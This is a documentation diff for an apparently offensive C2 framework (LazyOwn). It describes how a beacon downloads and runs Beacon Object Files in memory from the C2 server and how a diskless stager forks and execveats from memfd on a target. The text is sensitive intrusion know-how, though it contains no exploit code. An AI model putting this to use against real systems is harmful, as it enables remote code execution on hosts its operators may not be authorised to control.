@@ -29,10 +29,27 @@ BOFs, `blacksandbeacon` for Linux ELF BOFs + the in-memory RunELF runtime).
    `sessions/temp_uploads/bofs/<name>`.
 2. `bof_run <name> <beacon_client_id> [args...]` — queue
    `bof:https://<lhost>:<c2_port>/download/bofs/<name> <args>` on the C2;
-   the live beacon downloads the object over the malleable channel and
-   executes it in-process.
+   the live beacon downloads the object over the malleable channel and its
+   in-memory loader (`RunELF`) executes it. The loader is native to the
+   beacon (BlackSandBeacon), not to the LazyOwn Python shell.
 3. Results land in `sessions/<beacon_id>.records.jsonl` (beacon history)
    and `sessions/<ip>/c2/<hash>/beacon.txt`.
+
+## Process model and diskless staging
+
+The LazyOwn side stages and delivers the object; the beacon loads it in
+memory. For the diskless stager, `fork()` is the default: the parent exits
+so the shell returns and the detached child execveats the beacon from a
+`memfd` (nothing touches the target disk). That fork is **deliberate crash
+isolation and detachment, not stealth** — the process, memory and network
+behaviour stay observable.
+
+To keep the loader in the current process (for debugging or when a detached
+child is undesirable), set `BSB_INPROCESS=1`: the stager skips the fork and
+execveats in place. Tradeoff: the calling shell is replaced and a loader
+crash takes the caller down with it, which is why the fork remains the
+default. The native `RunELF` loader that executes the object lives in
+BlackSandBeacon, not here; LazyOwn only fetches and stages.
 
 ## Related commands
 
